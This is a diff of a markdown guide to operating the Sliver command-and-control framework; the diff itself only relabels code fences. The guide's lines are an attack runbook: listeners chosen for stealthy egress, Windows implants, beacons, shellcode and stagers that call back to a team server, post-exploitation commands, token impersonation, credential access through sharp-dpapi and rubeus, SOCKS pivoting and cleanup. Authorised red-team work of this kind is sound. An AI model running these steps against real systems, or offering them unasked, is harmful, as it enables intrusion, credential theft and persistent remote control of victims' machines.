@@ -117,7 +117,7 @@ sudo ./sliver-server
 
 Inside the `sliver >` console, confirm version and view help:
 
-```
+```text
 sliver > version
 sliver > help
 ```
@@ -126,7 +126,7 @@ sliver > help
 
 On the server, generate an operator config and start the multiplayer listener:
 
-```
+```text
 sliver > new-operator --name operator1 --lhost teamserver.example.com --save ./operator1.cfg
 sliver > multiplayer --lport 31337
 ```
@@ -144,7 +144,7 @@ client:
 Start one or more listeners. mTLS is the most robust; HTTPS blends with web
 traffic; DNS is the stealthiest egress for restrictive networks:
 
-```
+```text
 # Mutual TLS listener on 443
 sliver > mtls --lport 443
 
@@ -165,19 +165,19 @@ sliver > jobs
 
 Generate a session implant pointing at your mTLS endpoint:
 
-```
+```text
 sliver > generate --mtls teamserver.example.com:443 --os windows --arch amd64 --format exe --save /tmp/
 ```
 
 Generate a **beacon** with jitter for asynchronous, lower-noise operation:
 
-```
+```text
 sliver > generate beacon --mtls teamserver.example.com:443 --os windows --arch amd64 --seconds 60 --jitter 30 --save /tmp/
 ```
 
 Other useful formats and channels:
 
-```
+```text
 # HTTPS beacon, shellcode format for injection
 sliver > generate beacon --http teamserver.example.com --os windows --arch amd64 --format shellcode --save /tmp/
 
@@ -197,7 +197,7 @@ sliver > implants rm IMPLANT_NAME
 Host a stager for size-constrained delivery. First start a stage listener, then
 generate a matching stager:
 
-```
+```text
 sliver > profiles new --mtls teamserver.example.com:443 --format shellcode --os windows --arch amd64 win-stage
 sliver > stage-listener --url tcp://teamserver.example.com:8443 --profile win-stage
 sliver > generate stager --lhost teamserver.example.com --lport 8443 --arch amd64 --format c
@@ -207,7 +207,7 @@ sliver > generate stager --lhost teamserver.example.com --lport 8443 --arch amd6
 
 When an implant calls back, list and select it:
 
-```
+```text
 # Interactive sessions
 sliver > sessions
 sliver > use SESSION_ID
@@ -219,7 +219,7 @@ sliver > use BEACON_ID
 
 Inside an interactive session run core post-exploitation commands:
 
-```
+```text
 sliver (SESSION) > info
 sliver (SESSION) > whoami
 sliver (SESSION) > getprivs
@@ -232,14 +232,14 @@ sliver (SESSION) > execute -o whoami /all
 
 Get a system shell or run a command without spawning a noisy cmd.exe:
 
-```
+```text
 sliver (SESSION) > shell            # full interactive shell (noisy; use sparingly)
 sliver (SESSION) > execute -o ipconfig /all
 ```
 
 ### Step 7: Privilege escalation and credential access
 
-```
+```text
 # Migrate into another process / impersonate
 sliver (SESSION) > migrate PID
 sliver (SESSION) > make-token -u DOMAIN\\user -p Password123
@@ -254,7 +254,7 @@ sliver (SESSION) > seatbelt -group=system
 
 The armory installs BOFs and .NET assemblies for in-memory use:
 
-```
+```sql
 sliver > armory                     # list available packages
 sliver > armory install all         # or: armory install rubeus / sharpdpapi / etc.
 sliver > armory update
@@ -263,7 +263,7 @@ sliver > armory update
 Once installed, the alias/extension is available inside a session as a
 first-class command:
 
-```
+```text
 sliver (SESSION) > sharp-dpapi triage
 sliver (SESSION) > sa-whoami        # SA = situational awareness BOFs
 sliver (SESSION) > inline-execute-assembly /opt/tools/Seatbelt.exe -group=all
@@ -274,7 +274,7 @@ sliver (SESSION) > inline-execute-assembly /opt/tools/Seatbelt.exe -group=all
 Sliver supports named-pipe and TCP pivots plus SOCKS/port-forwarding for
 tooling:
 
-```
+```text
 # Start a SOCKS5 proxy over the implant for proxychains-driven tools
 sliver (SESSION) > socks5 start --port 1081
 
@@ -291,7 +291,7 @@ sliver (SESSION) > pivots                # list active pivot graph
 
 Remove implants, close sessions, and stop listeners at engagement end:
 
-```
+```text
 sliver (SESSION) > kill              # terminate the implant cleanly
 sliver > jobs -k JOB_ID             # stop a specific listener
 sliver > implants rm IMPLANT_NAME
